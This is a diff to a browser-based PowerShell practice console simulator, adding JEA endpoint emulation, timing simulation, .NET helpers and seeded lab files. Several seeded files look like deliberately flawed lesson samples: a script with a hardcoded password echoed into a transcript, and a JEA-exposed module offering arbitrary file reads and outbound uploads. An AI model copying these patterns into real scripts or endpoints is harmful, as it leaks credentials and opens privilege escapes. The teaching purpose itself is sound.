+    Object.keys(this.jeaConfigs()).forEach(function (k) { var c = self.jeaConfigs()[k]; out.push({ __type: 'PSSessionConfig', Name: c.name, PSVersion: '5.1', StartupScript: '', RunAsUser: c.virtual ? '(virtual account)' : '', Permission: c.roles.map(function (r) { return r.group + ' AccessAllowed'; }).join(', ') }); });
+    var n = b.get('Name', 0); if (n !== undefined) { var re = wildToRe(n); out = out.filter(function (o) { return re.test(o.Name); }); }
+    return out;
+  });
+  var X3_JEA_DEFAULT = ['clear-host', 'exit-pssession', 'get-command', 'get-formatdata', 'get-help', 'measure-object', 'out-default', 'select-object'];
+  var _invokeX3 = COMMANDS['invoke-command'].impl;
+  COMMANDS['invoke-command'].impl = function (b, input, ctx) {
+    if (!b.has('ConfigurationName')) return _invokeX3.call(this, b, input, ctx);
+    var cn = toStr(b.get('ConfigurationName')), conf = this.jeaConfigs()[cn.toLowerCase()];
+    if (/^microsoft\.powershell$/i.test(cn)) { var b0 = Object.create(b); b0.has = function (n) { return /^configurationname$/i.test(n) ? false : b.has(n); }; return _invokeX3.call(this, b0, input, ctx); }
+    var target = b.has('ComputerName') ? toStr(toArr(b.get('ComputerName'))[0]).split('.')[0].toUpperCase() : COMPUTER;
+    if (target === 'LOCALHOST' || target === '.') target = COMPUTER;
+    if (!conf || conf.host !== target) throw new PSError('Invoke-Command : [' + target.toLowerCase() + '] Connecting to remote server ' + target.toLowerCase() + ' failed with the following error message : The WS-Management service cannot process the request. Cannot find the ' + cn + ' session configuration in the WSMan: drive on the ' + target + ' computer.');
+    var member = conf.roles.some(function (r) { return /lab admins|web operators/i.test(r.group); });
+    if (!member) throw new PSError('Invoke-Command : [' + target.toLowerCase() + '] Connecting to remote server failed: Access is denied. (Your account isn\'t in any group in RoleDefinitions.)');
+    var b2 = Object.create(b); b2.has = function (n) { return /^configurationname$/i.test(n) ? false : b.has(n); };
+    var saved = this._jea, keepFns = this.functions || (this.functions = {}), mod = this.node('C:\\Program Files\\WindowsPowerShell\\Modules\\LabTools\\LabTools.psm1');
+    this.functions = Object.create(keepFns);
+    try { if (mod) this.runSub(mod.content); this._jea = conf; return _invokeX3.call(this, b2, input, ctx); } finally { this._jea = saved; this.functions = keepFns; }
+  };
+  var _runCmdJea = Session.prototype.runCommand;
+  Session.prototype.runCommand = function (el, input, isFirst) {
+    var conf = this._jea;
+    if (conf && el && el.name && !el.callee) {
+      var ln = toStr(el.name).toLowerCase(), c = conf.cmds[ln];
+      var visible = !!c || X3_JEA_DEFAULT.indexOf(ln) >= 0 || conf.external.some(function (x) { return x.toLowerCase().replace(/\.exe$/, '') === ln.replace(/\.exe$/, ''); });
+      if (!visible) throw new PSError("The term '" + el.name + "' is not recognized as the name of a cmdlet, function, script file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct and try again.");
+      if (ln === 'get-command') {
+        var list = Object.keys(conf.cmds).map(function (k) { return conf.cmds[k].name; }).concat(['Clear-Host', 'Exit-PSSession', 'Get-Command', 'Get-FormatData', 'Get-Help', 'Measure-Object', 'Out-Default', 'Select-Object']).sort();
+        return list.map(function (n) { return { __type: 'CommandInfo', CommandType: /^(clear-host|exit-pssession|get-command|get-formatdata|get-help|measure-object|out-default|select-object)$/i.test(n) ? 'Function' : (COMMANDS[n.toLowerCase()] ? 'Cmdlet' : 'Function'), Name: n, Version: '', Source: '', __verb: n.split('-')[0], __noun: n.split('-')[1] || '' }; });
+      }
+      if (c && c.param && c.set) {
+        var self = this, val = null;
+        el.args.forEach(function (a, i) { if ((a.name && a.name.toLowerCase() === c.param.toLowerCase()) || (!a.name && val === null && i === 0)) val = self.evalExpr(a.value); });
+        toArr(val).forEach(function (v) {
+          if (c.set.map(function (s) { return s.toLowerCase(); }).indexOf(toStr(v).toLowerCase()) < 0) throw new PSError('Cannot validate argument on parameter \'' + c.param + '\'. The argument "' + toStr(v) + '" does not belong to the set "' + c.set.join(',') + '" specified by the ValidateSet attribute. Supply an argument that is in the set and then try the command again.');
+        });
+      }
+    }
+    if (conf && c && this.functions && this.functions[toStr(el.name).toLowerCase()]) {
+      this._jea = null;
+      try { return _runCmdJea.call(this, el, input, isFirst); } finally { this._jea = conf; }
+    }
+    return _runCmdJea.call(this, el, input, isFirst);
+  };
+
+  // ---- files for the Expert lessons ----
+  var _makeFsX3 = makeFs;
+  makeFs = function () {
+    var fs = _makeFsX3();
+    var dir = function (p) { if (!fs[p.toLowerCase()]) fs[p.toLowerCase()] = { type: 'dir', path: p, mtime: daysAgo(20, 9), ctime: daysAgo(300, 9) }; };
+    var file = function (p, c, age) { var d = daysAgo(age === undefined ? 3 : age, 10); fs[p.toLowerCase()] = { type: 'file', path: p, content: c, mtime: d, ctime: d }; };
+    ['C:\\Program Files\\WindowsPowerShell', 'C:\\Program Files\\WindowsPowerShell\\Modules', 'C:\\Program Files\\WindowsPowerShell\\Modules\\LabTools', 'C:\\Program Files\\WindowsPowerShell\\Modules\\LabTools\\RoleCapabilities',
+      'C:\\Lab\\Transcripts', 'C:\\Lab\\JEA', 'C:\\Lab\\WebLogs\\iis', 'D:\\Reports'].forEach(dir);
+    file('D:\\Reports\\nightly.csv', 'Date,Orders,Failed\r\n' + isoDay(daysAgo(1)) + ',4127,3\r\n', 1);
+    file('C:\\Program Files\\WindowsPowerShell\\Modules\\LabTools\\LabTools.psm1', [
+      '# LabTools: small helpers for the lab web servers.',
+      '',
+      'function Get-LabCertStatus {',
+      '    param([int]$Days = 30)',
+      '    Get-ChildItem -Path Cert:\\LocalMachine\\My | ForEach-Object {',
+      '        [pscustomobject]@{ Subject = $_.Subject; NotAfter = $_.NotAfter; DaysLeft = [int]($_.NotAfter - (Get-Date)).TotalDays; Soon = $_.NotAfter -lt (Get-Date).AddDays($Days) }',
+      '    }',
+      '}',
+      '',
+      'function Get-LabFileText {',
+      '    param([Parameter(Mandatory)][string]$Path)',
+      '    [System.IO.File]::ReadAllText($Path)',
+      '}',
+      '',
+      'function New-LabReportName {',
+      '    "report-$((Get-Date).ToString(\'yyyyMMdd\'))-$([guid]::NewGuid().ToString().Substring(0, 8)).csv"',
+      '}',
+      '',
+      'function Send-LabAlert {',
+      '    param([Parameter(Mandatory)][string]$Message)',
+      '    $client = New-Object System.Net.WebClient',
+      '    $client.UploadString(\'http://lab-mon01:17778/alert\', $Message)',
+      '}',
+      '',
+      'function Restart-LabSite {',
+      '    Restart-WebAppPool -Name LabAppPool',
+      '    "LabAppPool restarted on $env:COMPUTERNAME"',
+      '}'].join('\r\n') + '\r\n', 20);
+    file('C:\\Lab\\Scripts\\Send-NightlyReport.ps1', [
+      '# Sends the nightly report to the share. Runs as a scheduled task on LAB-WEB01.',
+      '$server = \'LAB-SQL01\'',
+      '$user = \'LAB\\svc-report\'',
+      '$password = \'Not-A-Real-Passw0rd!\'',
+      '$secure = ConvertTo-SecureString -String $password -AsPlainText -Force',
+      '$cred = New-Object System.Management.Automation.PSCredential($user, $secure)',
+      'Write-Verbose "Connecting to $server as $user with $password"',
+      'Invoke-Command -ComputerName $server -Credential $cred -ScriptBlock { Get-ChildItem -Path D:\\Reports }'].join('\r\n') + '\r\n', 40);
+    file('C:\\Lab\\Transcripts\\PowerShell_transcript.LAB-WEB01.' + isoDay(daysAgo(6)).replace(/-/g, '') + '.txt', [
+      '**********************', 'Windows PowerShell transcript start', 'Username: LAB\\svc-report', 'Machine: LAB-WEB01 (Microsoft Windows NT 10.0.20348.0)', '**********************',
+      'PS C:\\Lab\\Scripts> .\\Send-NightlyReport.ps1 -Verbose', 'VERBOSE: Connecting to LAB-SQL01 as LAB\\svc-report with Not-A-Real-Passw0rd!', '', '    Directory: D:\\Reports', '', 'Mode                 LastWriteTime         Length Name',
+      '-a----        ' + fmtDate(daysAgo(6), 'M/d/yyyy') + '   2:00 AM          88213 nightly.csv', '**********************', 'Windows PowerShell transcript end', '**********************'].join('\r\n') + '\r\n', 6);
+    file('C:\\Lab\\Transcripts\\PowerShell_transcript.LAB-WEB01.' + isoDay(daysAgo(2)).replace(/-/g, '') + '.txt', [
+      '**********************', 'Windows PowerShell transcript start', 'Username: LAB\\Test', '**********************', 'PS C:\\Users\\Test> Get-Service -Name W3SVC', '', 'Status   Name               DisplayName', '------   ----               -----------', 'Running  W3SVC              World Wide Web Publishing Service', '**********************', 'Windows PowerShell transcript end', '**********************'].join('\r\n') + '\r\n', 2);
+    [[3, 'LAB-WEB01', '10.10.20.21', 7], [4, 'LAB-WEB01', '10.10.20.21', 13], [3, 'LAB-WEB02', '10.10.20.22', 19]].forEach(function (x) {
+      file('C:\\Lab\\WebLogs\\iis\\' + x[1] + '_u_ex' + ymd(daysAgo(x[0])) + '.log', i3BusyLog(daysAgo(x[0]), x[2], x[3]), x[0]);
+    });
+    return fs;
+  };
+
+
+  // ---- a few more .NET static members for the Expert .NET lesson ----
+  var _staticX4 = Session.prototype.staticMember;
+  Session.prototype.staticMember = function (type, name) {
+    var t = type.toLowerCase().replace(/^system\./, ''), n = name.toLowerCase(), self = this, SM = function (fn) { return { __type: 'StaticMethod', fn: fn }; };
+    if (t === 'io.path') {
+      var leaf = function (p) { p = toStr(p); var i = Math.max(p.lastIndexOf('\\'), p.lastIndexOf('/')); return p.substr(i + 1); };
+      var m = {
+        getfilename: leaf,
+        getextension: function (p) { var l = leaf(p), i = l.lastIndexOf('.'); return i > 0 ? l.substr(i) : ''; },
+        getfilenamewithoutextension: function (p) { var l = leaf(p), i = l.lastIndexOf('.'); return i > 0 ? l.substr(0, i) : l; },
+        getdirectoryname: function (p) { p = toStr(p); var i = p.lastIndexOf('\\'); return i > 0 ? p.substr(0, i) : null; },
+        changeextension: function (p, e) { p = toStr(p); var l = leaf(p), i = l.lastIndexOf('.'); var base = i > 0 ? p.substr(0, p.length - l.length + i) : p; return base + (toStr(e).charAt(0) === '.' ? '' : '.') + toStr(e); },
+        gettempfilename: function () { var f = 'C:\\Users\\' + self.user + '\\AppData\\Local\\Temp\\tmp' + Math.floor(Math.random() * 65535).toString(16).toUpperCase() + '.tmp'; self.writeFile(f, ''); return f; },
+        getrandomfilename: function () { return Math.random().toString(36).substr(2, 8) + '.' + Math.random().toString(36).substr(2, 3); }
+      };
+      if (m[n]) return SM(m[n]);
+    }
+    if (t === 'io.file') {
+      var need = function (p) { var nd = self.node(toStr(p)); if (!nd || nd.type !== 'file') throw new PSError('Exception calling "' + name + '" with "1" argument(s): "Could not find file \'' + toStr(p) + '\'."'); return nd; };
+      if (n === 'readalltext') return SM(function (p) { return need(p).content || ''; });
+      if (n === 'readalllines') return SM(function (p) { return (need(p).content || '').replace(/\r?\n$/, '').split(/\r?\n/); });
+      if (n === 'writealltext') return SM(function (p, c) { self.writeFile(toStr(p), toStr(c)); });
+      if (n === 'appendalltext') return SM(function (p, c) { self.writeFile(toStr(p), toStr(c), true); });
+    }
+    if (t === 'guid' && n === 'newguid') return SM(function () { return 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, function (c) { var r = Math.random() * 16 | 0; return (c === 'x' ? r : (r & 3 | 8)).toString(16); }); });
+    if (t === 'guid' && n === 'empty') return '00000000-0000-0000-0000-000000000000';
+    if (t === 'environment' && n === 'processorcount') return 4;
+    if (t === 'environment' && n === 'newline') return '\r\n';
+    if (t === 'environment' && n === 'getenvironmentvariable') return SM(function (v) { var r = self.vars['env:' + toStr(v).toLowerCase()]; return r === undefined ? null : r; });
+    if (t === 'net.dns' && n === 'gethostaddresses') return SM(function (h) {
+      var map = { 'lab-web01': '10.10.20.21', 'lab-web02': '10.10.20.22', 'lab-sql01': '10.10.20.31', 'localhost': '127.0.0.1' }, k = toStr(h).split('.')[0].toLowerCase();
+      if (!map[k]) throw new PSError('Exception calling "GetHostAddresses" with "1" argument(s): "No such host is known"');
+      return [{ __type: 'IPAddress', IPAddressToString: map[k], AddressFamily: 'InterNetwork' }];
+    });
+    return _staticX4.call(this, type, name);
+  };
+
+
+  // ---- pretend timing, so Measure-Command shows the differences real PowerShell would ----
+  // The practice console runs in a browser, so its own speed says nothing about real
+  // PowerShell. Slow operations add simulated milliseconds, and Measure-Command reports them.
+  Session.prototype.simCost = function (ms) { this._simMs = (this._simMs || 0) + ms; };
+  function x4Wrap(name, fn) { var orig = COMMANDS[name].impl; COMMANDS[name].impl = function (b, input, ctx) { return fn.call(this, orig, b, input, ctx); }; }
+  x4Wrap('measure-command', function (orig, b, input, ctx) {
+    var before = this._simMs || 0, t0 = Date.now();
+    orig.call(this, b, input, ctx);
+    var real = Date.now() - t0, ms = Math.round(real * 0.2 + ((this._simMs || 0) - before) + 2 + Math.random() * 6);
+    var ts = makeTimeSpan(ms); ts.Ticks = ms * 10000; return ts;
+  });
+  x4Wrap('foreach-object', function (orig, b, input, ctx) { if (input) this.simCost(input.length * 0.012); return orig.call(this, b, input, ctx); });
+  x4Wrap('where-object', function (orig, b, input, ctx) { if (input) this.simCost(input.length * 0.008); return orig.call(this, b, input, ctx); });
+  x4Wrap('start-sleep', function (orig, b, input, ctx) {
+    var v = b.has('Milliseconds') ? Number(b.get('Milliseconds')) : Number(b.get('Seconds', 0) || 0) * 1000;
+    this.simCost(isNaN(v) ? 0 : v); return orig.call(this, b, input, ctx);
+  });
+  x4Wrap('test-connection', function (orig, b, input, ctx) {
+    var self = this, count = b.has('Count') ? Number(b.get('Count')) : 4;
+    toArr(b.get('ComputerName', 0)).forEach(function (n) { self.simCost(LAB_SERVERS.indexOf(toStr(n).toLowerCase()) >= 0 ? 8 + (count - 1) * 1000 : 2300); });
+    return orig.call(this, b, input, ctx);
+  });
+  x4Wrap('invoke-command', function (orig, b, input, ctx) {
+    if (b.has('ComputerName') || b.has('Session')) {
+      var n = toArr(b.get('ComputerName') || b.get('Session')).length, bad = toArr(b.get('ComputerName') || []).filter(function (c) { return LAB_SERVERS.indexOf(toStr(c).toLowerCase()) < 0; }).length;
+      // Remote computers run at the same time, so the cost is about one connection, not one each.
+      this.simCost((b.has('Session') ? 20 : 160) + n * 12 + (bad ? 2100 : 0));
+    }
+    return orig.call(this, b, input, ctx);
+  });
+  x4Wrap('get-service', function (orig, b, input, ctx) { if (b.has('ComputerName')) this.simCost(toArr(b.get('ComputerName')).length * 110); var r = orig.call(this, b, input, ctx); this.simCost(toArr(r).length * 0.05); return r; });
+  x4Wrap('get-ciminstance', function (orig, b, input, ctx) {
+    var r = orig.call(this, b, input, ctx), n = toArr(r).length;
+    if (b.has('CimSession')) this.simCost(toArr(b.get('CimSession')).length * 14 + n * 0.6);
+    else if (b.has('ComputerName')) this.simCost(toArr(b.get('ComputerName')).length * 140 + n * 0.6);
+    else this.simCost(6 + n * 0.3);
+    return r;
+  });
+  x4Wrap('new-cimsession', function (orig, b, input, ctx) { this.simCost(120 + toArr(b.get('ComputerName', 0) || []).length * 15); return orig.call(this, b, input, ctx); });
+  // Jobs really run at once in the practice console, but they show as Running until enough
+  // pretend time has passed, so Get-Job -State Running, Wait-Job and throttling behave.
+  x4Wrap('start-job', function (orig, b, input, ctx) {
+    var before = this._simMs || 0, job = orig.call(this, b, input, ctx);
+    var body = (this._simMs || 0) - before; this._simMs = before + 30;
+    if (job) { job.__final = job.State; job.__finalMore = job.HasMoreData; job.__endAt = this._simMs + body + 420; job.State = 'Running'; }
+    return job;
+  });
+  function x4Refresh(session) {
+    var now = session._simMs || 0;
+    session.jobs().forEach(function (j) { if (j.__endAt !== undefined && j.State === 'Running' && now >= j.__endAt) j.State = j.__final; });
+  }
+  function x4WaitJobs(session, jobs, timeoutMs) {
+    var latest = session._simMs || 0, start = latest;
+    toArr(jobs).forEach(function (j) { if (j && j.State === 'Running' && j.__endAt > latest) latest = j.__endAt; });
+    if (timeoutMs !== undefined && latest - start > timeoutMs) latest = start + timeoutMs;
+    session._simMs = latest; x4Refresh(session);
+  }
+  x4Wrap('get-job', function (orig, b, input, ctx) {
+    x4Refresh(this);
+    var st = b.has('State') ? toStr(b.get('State')).toLowerCase() : null, b2 = b;
+    if (st) { b2 = Object.create(b); b2.has = function (n) { return /^state$/i.test(n) ? false : b.has(n); }; }
+    var r = toArr(orig.call(this, b2, input, ctx));
+    return st ? r.filter(function (j) { return toStr(j.State).toLowerCase() === st; }) : r;
+  });
+  x4Wrap('wait-job', function (orig, b, input, ctx) {
+    x4Refresh(this);
+    var r = toArr(orig.call(this, b, input, ctx));
+    x4WaitJobs(this, r, b.has('Timeout') ? Number(b.get('Timeout')) * 1000 : undefined);
+    return b.has('Timeout') ? r.filter(function (j) { return j.State !== 'Running'; }) : r;
+  });
+  x4Wrap('receive-job', function (orig, b, input, ctx) {
+    x4Refresh(this);
+    var jobs = input && input.length ? input : (b.has('Job') ? toArr(b.get('Job')) : null);
+    if (b.sw('Wait')) x4WaitJobs(this, jobs || this.jobs());
+    var running = toArr(jobs || this.jobs()).filter(function (j) { return j && j.State === 'Running'; });
+    if (!running.length) return orig.call(this, b, input, ctx);
+    // Still-running jobs have nothing to hand over yet.
+    var keep = running.map(function (j) { var m = j.HasMoreData; j.HasMoreData = false; return [j, m]; });
+    try { return orig.call(this, b, input, ctx); } finally { keep.forEach(function (k) { k[0].HasMoreData = k[1]; }); }
+  });
+
+
+  var _makeFsX4 = makeFs;
+  makeFs = function () {
+    var fs = _makeFsX4(), d = daysAgo(9, 10);
+    fs['c:\\lab\\scripts\\get-slowreport.ps1'] = { type: 'file', path: 'C:\\Lab\\Scripts\\Get-SlowReport.ps1', content: '# Builds a morning report: server details and the number of server errors\r\n# in the IIS logs. It works, but it\'s slow. (Day 13 lab)\r\n$servers = \'LAB-WEB01\', \'LAB-WEB02\', \'LAB-SQL01\'\r\n$report = @()\r\nforeach ($server in $servers) {\r\n    if (Test-Connection -ComputerName $server -Quiet) {\r\n        $os = Get-CimInstance -ComputerName $server -ClassName Win32_OperatingSystem\r\n        $services = Get-CimInstance -ComputerName $server -ClassName Win32_Service\r\n        $stopped = $services | Where-Object { $_.StartMode -eq \'Auto\' -and $_.State -ne \'Running\' }\r\n        $disks = Get-CimInstance -ComputerName $server -ClassName Win32_LogicalDisk | Where-Object { $_.DriveType -eq 3 }\r\n        $report += [pscustomobject]@{\r\n            Server      = $server\r\n            LastBoot    = $os.LastBootUpTime\r\n            StoppedAuto = ($stopped.Name -join \', \')\r\n            Disks       = ($disks.DeviceID -join \', \')\r\n        }\r\n    }\r\n}\r\n$errors = @()\r\nforeach ($file in Get-ChildItem -Path C:\\Lab\\WebLogs\\iis -Filter *.log) {\r\n    foreach ($line in Get-Content -Path $file.FullName) {\r\n        if ($line -match \' 500 \\d+ \\d+ \\d+$\') { $errors += $line }\r\n    }\r\n}\r\n$report\r\n"Server errors in the logs: $($errors.Count)"\r\n', mtime: d, ctime: d };
+    return fs;
+  };
+
+
+  // Windows Forms can't show a window in a browser: say so plainly.
+  var X4_FORMS = "Windows Forms windows can't open in the practice console, because it runs in your browser. Run this part on your lab VM.";
+  x4Wrap('new-object', function (orig, b, input, ctx) {
+    var tn = toStr(b.get('TypeName', 0) || '');
+    if (/windows\.forms|^(system\.)?drawing\./i.test(tn)) throw new PSError(X4_FORMS, 'unsupported');
+    return orig.call(this, b, input, ctx);
+  });
+  var _staticX4b = Session.prototype.staticMember;
+  Session.prototype.staticMember = function (type, name) {
+    if (/windows\.forms|^(system\.)?drawing\./i.test(type)) throw new PSError(X4_FORMS, 'unsupported');
+    return _staticX4b.call(this, type, name);
+  };
+
+
+  // ---- more core .NET types for the Expert .NET lesson ----
+  function x4Uri(u) {
+    var m = /^([a-z][a-z0-9+.-]*):\/\/([^\/:?#]+)(?::(\d+))?([^?#]*)(\?[^#]*)?/i.exec(toStr(u));
+    if (!m) throw new PSError('Cannot convert value "' + toStr(u) + '" to type "System.Uri". Error: "Invalid URI: The format of the URI could not be determined."');
+    var def = { http: 80, https: 443, ftp: 21 }[m[1].toLowerCase()] || -1;
+    return { __type: 'Uri', AbsoluteUri: toStr(u), Scheme: m[1].toLowerCase(), Host: m[2].toLowerCase(), Port: m[3] ? Number(m[3]) : def, AbsolutePath: m[4] || '/', Query: m[5] || '', IsDefaultPort: !m[3] || Number(m[3]) === def };
+  }
+  DEFAULT_PROPS.Uri = ['AbsolutePath', 'AbsoluteUri', 'Host', 'Port', 'Query', 'Scheme'];
+  var _castX4 = Session.prototype.cast;
+  Session.prototype.cast = function (type, v) {
+    var t = toStr(type).toLowerCase().replace(/^system\./, '');
+    if (t === 'uri' && typeof v === 'string') return x4Uri(v);
+    return _castX4.call(this, type, v);
+  };
+  function x4ParseDate(text, fmt) {
+    text = toStr(text); var m;
+    if (fmt) {
+      var f = toStr(fmt), map = { yyyy: '(\\d{4})', MM: '(\\d{2})', dd: '(\\d{2})', HH: '(\\d{2})', mm: '(\\d{2})', ss: '(\\d{2})' }, order = [];
+      var re = new RegExp('^' + f.replace(/yyyy|MM|dd|HH|mm|ss/g, function (k) { order.push(k); return map[k]; }).replace(/\./g, '\\.') + '$');
+      m = re.exec(text);
+      if (!m) throw new PSError('Exception calling "ParseExact" with "3" argument(s): "String \'' + text + '\' was not recognized as a valid DateTime."');
+      var v = { yyyy: 1, MM: 1, dd: 1, HH: 0, mm: 0, ss: 0 }; order.forEach(function (k, i) { v[k] = Number(m[i + 1]); });
+      return new Date(v.yyyy, v.MM - 1, v.dd, v.HH, v.mm, v.ss);
+    }
+    if ((m = /^(\d{4})-(\d{2})-(\d{2})(?:[ T](\d{2}):(\d{2})(?::(\d{2}))?)?$/.exec(text))) return new Date(+m[1], m[2] - 1, +m[3], +(m[4] || 0), +(m[5] || 0), +(m[6] || 0));
+    if ((m = /^(\d{1,2})\/(\d{1,2})\/(\d{4})(?: (\d{1,2}):(\d{2})(?::(\d{2}))?\s*(AM|PM)?)?$/i.exec(text))) { var h = +(m[4] || 0); if (m[7] && /pm/i.test(m[7]) && h < 12) h += 12; if (m[7] && /am/i.test(m[7]) && h === 12) h = 0; return new Date(+m[3], m[1] - 1, +m[2], h, +(m[5] || 0), +(m[6] || 0)); }
+    throw new PSError('Exception calling "Parse" with "1" argument(s): "String \'' + text + '\' was not recognized as a valid DateTime."');
+  }
+  var _staticX4c = Session.prototype.staticMember;
+  Session.prototype.staticMember = function (type, name) {
+    var t = type.toLowerCase().replace(/^system\./, ''), n = name.toLowerCase(), SM = function (fn) { return { __type: 'StaticMethod', fn: fn }; };
+    if (t === 'datetime' && n === 'parse') return SM(function (x) { return x4ParseDate(x); });
+    if (t === 'datetime' && n === 'parseexact') return SM(function (x, f) { return x4ParseDate(x, f); });
+    if (t === 'datetime' && n === 'daysinmonth') return SM(function (y, m) { return new Date(Number(y), Number(m), 0).getDate(); });
+    if (t === 'string' && n === 'join') return SM(function (sep) { var rest = Array.prototype.slice.call(arguments, 1); if (rest.length === 1) rest = toArr(rest[0]); return rest.map(toStr).join(toStr(sep)); });
+    if (t === 'string' && n === 'isnullorwhitespace') return SM(function (x) { return x === null || x === undefined || toStr(x).trim() === ''; });
+    if (t === 'string' && n === 'format') return SM(function (f) { return formatOp(toStr(f), Array.prototype.slice.call(arguments, 1)); });
+    if (t === 'timespan' && /^from(days|hours|minutes|seconds|milliseconds)$/.test(n)) {
+      var mult = { fromdays: 86400000, fromhours: 3600000, fromminutes: 60000, fromseconds: 1000, frommilliseconds: 1 }[n];
+      return SM(function (x) { var ts = makeTimeSpan(Number(x) * mult); ts.Ticks = Number(x) * mult * 10000; return ts; });
+    }
+    if ((t === 'int' || t === 'int32') && n === 'parse') return SM(function (x) { if (!/^\s*[+-]?\d+\s*$/.test(toStr(x))) throw new PSError('Exception calling "Parse" with "1" argument(s): "Input string was not in a correct format."'); return parseInt(toStr(x), 10); });
+    if ((t === 'int' || t === 'int32') && n === 'maxvalue') return 2147483647;
+    if ((t === 'int' || t === 'int32') && n === 'minvalue') return -2147483648;
+    if (t === 'net.ipaddress' && n === 'parse') return SM(function (x) {
+      var ok = /^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})$/.exec(toStr(x));
+      if (!ok || ok.slice(1).some(function (o) { return Number(o) > 255; })) throw new PSError('Exception calling "Parse" with "1" argument(s): "An invalid IP address was specified."');
+      return { __type: 'IPAddress', IPAddressToString: toStr(x), AddressFamily: 'InterNetwork' };
+    });
+    if (t === 'uri' && n === 'new') return SM(function (u) { return x4Uri(u); });
+    return _staticX4c.call(this, type, name);
+  };
+  // PowerShell classes and enums: not in the practice console.
+  var _runCmdX4 = Session.prototype.runCommand;
+  Session.prototype.runCommand = function (el, input, isFirst) {
+    if (el && !el.callee && /^(class|enum)$/i.test(toStr(el.name))) throw new PSError("PowerShell classes and enums aren't in the practice console. Try this block on your lab VM.", 'unsupported');
+    return _runCmdX4.call(this, el, input, isFirst);
+  };
+
+
+  // Preference variables have defaults even before anyone sets them.
+  var X4_PREFS = { confirmpreference: 'High', erroractionpreference: 'Continue', verbosepreference: 'SilentlyContinue', warningpreference: 'Continue', debugpreference: 'SilentlyContinue', whatifpreference: false, informationpreference: 'SilentlyContinue' };
+  var _getVarX4 = Session.prototype.getVar;
+  Session.prototype.getVar = function (name) {
+    var v = _getVarX4.apply(this, arguments);
+    if ((v === undefined || v === null) && typeof name === 'string' && X4_PREFS.hasOwnProperty(name.toLowerCase())) return X4_PREFS[name.toLowerCase()];
+    return v;
+  };
+
+
+  // about_ topics shipped in a module's en-US folder.
+  x4Wrap('get-help', function (orig, b, input, ctx) {
+    var nm = toStr(b.get('Name', 0) || '');
+    if (/^about_/i.test(nm)) {
+      var self = this, hit = null;
+      Object.keys(this.fs).forEach(function (k) { var n = self.fs[k]; if (!hit && n.type === 'file' && /\\modules\\[^\\]+\\en-us\\[^\\]+\.help\.txt$/i.test(n.path) && self.leafOf(n.path).toLowerCase() === nm.toLowerCase() + '.help.txt') hit = n; });
+      if (hit) return (hit.content || '').replace(/\r?\n$/, '').split(/\r?\n/);
+    }
+    return orig.call(this, b, input, ctx);
+  });
+
+
+  // Get-Command -Module loads a module from the Modules folder first, as real PowerShell does.
+  x4Wrap('get-command', function (orig, b, input, ctx) {
+    if (b.has('Module')) {
+      var self = this;
+      toArr(b.get('Module')).forEach(function (m) {
+        var name = toStr(m), psm = self.node('C:\\Program Files\\WindowsPowerShell\\Modules\\' + name + '\\' + name + '.psm1');
+        if (psm && !(self._x4Loaded || {})[name.toLowerCase()]) {
+          (self._x4Loaded = self._x4Loaded || {})[name.toLowerCase()] = true;
+          try { self.runSub('Import-Module ' + name); } catch (e) { }
+        }
+      });
+    }
+    return orig.call(this, b, input, ctx);
+  });
+
+
+  // ---- an internal module repository on a file share ----
+  var _makeFsX4b = makeFs;
+  makeFs = function () {
+    var fs = _makeFsX4b(), d = daysAgo(60, 9);
+    fs['\\\\lab-fs01\\psrepo'] = { type: 'dir', path: '\\\\LAB-FS01\\PSRepo', mtime: d, ctime: d };
+    return fs;
+  };
+  Session.prototype.psRepos = function () {
+    return this._psRepos || (this._psRepos = [{ __type: 'PSRepository', Name: 'PSGallery', InstallationPolicy: 'Untrusted', SourceLocation: 'https://www.powershellgallery.com/api/v2' }]);
+  };
+  DEFAULT_PROPS.PSRepository = ['Name', 'InstallationPolicy', 'SourceLocation'];
+  DEFAULT_PROPS.PSRepositoryItemInfo = ['Version', 'Name', 'Repository', 'Description'];
+  function x4Repo(session, name) {
+    var r = session.psRepos().filter(function (x) { return x.Name.toLowerCase() === toStr(name).toLowerCase(); })[0];
+    if (!r) throw new PSError("Unable to find repository '" + toStr(name) + "'. Use Get-PSRepository to see all available repositories.");
+    return r;
+  }
+  function x4Packages(session, repo) {
+    var dir = repo.SourceLocation.toLowerCase(), out = [];
+    Object.keys(session.fs).forEach(function (k) {
+      var n = session.fs[k];
+      if (n.type === 'file' && k.indexOf(dir + '\\') === 0 && /\.nupkg$/i.test(k)) { try { var pk = JSON.parse(n.content); pk.__file = n.path; out.push(pk); } catch (e) { } }
+    });
+    return out;
+  }
+  function x4VerCmp(a, b) { var x = toStr(a).split('.').map(Number), y = toStr(b).split('.').map(Number); for (var i = 0; i < 4; i++) { var d = (x[i] || 0) - (y[i] || 0); if (d) return d; } return 0; }
+  def('Register-PSRepository', 'Registers a module repository, such as a folder on a file share, so modules can be published to it and installed from it.', function (b) {
+    var name = toStr(b.get('Name', 0)), src = toStr(b.get('SourceLocation') || '');
+    if (!name || !src) throw new PSError('Register-PSRepository needs -Name and -SourceLocation.');
+    if (this.psRepos().some(function (r) { return r.Name.toLowerCase() === name.toLowerCase(); })) throw new PSError("Register-PSRepository : The repository '" + name + "' already exists.");
+    var nd = this.node(src);
+    if (!/^https?:/i.test(src) && (!nd || nd.type !== 'dir')) throw new PSError("Register-PSRepository : The specified Uri '" + src + "' for parameter 'SourceLocation' is an invalid Web Uri. Please ensure that it meets the Web Uri requirements.");
+    this.psRepos().push({ __type: 'PSRepository', Name: name, InstallationPolicy: b.has('InstallationPolicy') ? toStr(b.get('InstallationPolicy')) : 'Untrusted', SourceLocation: nd ? nd.path : src });
+    return [];
+  });
+  def('Get-PSRepository', 'Lists the registered module repositories.', function (b) {
+    var n = b.get('Name', 0), list = this.psRepos();
+    if (n !== undefined) { var re = wildToRe(n); list = list.filter(function (r) { return re.test(r.Name); }); }
+    return list;
+  });
+  def('Unregister-PSRepository', 'Removes a registered module repository.', function (b) { var r = x4Repo(this, b.get('Name', 0)); this._psRepos = this.psRepos().filter(function (x) { return x !== r; }); return []; });
+  def('Set-PSRepository', 'Changes a registered repository, such as whether it is trusted.', function (b) { var r = x4Repo(this, b.get('Name', 0)); if (b.has('InstallationPolicy')) r.InstallationPolicy = toStr(b.get('InstallationPolicy')); return []; });
+  def('Update-ModuleManifest', 'Changes values in an existing module manifest, such as the version.', function (b) {
+    var p = toStr(b.get('Path', 0)), nd = this.node(p);
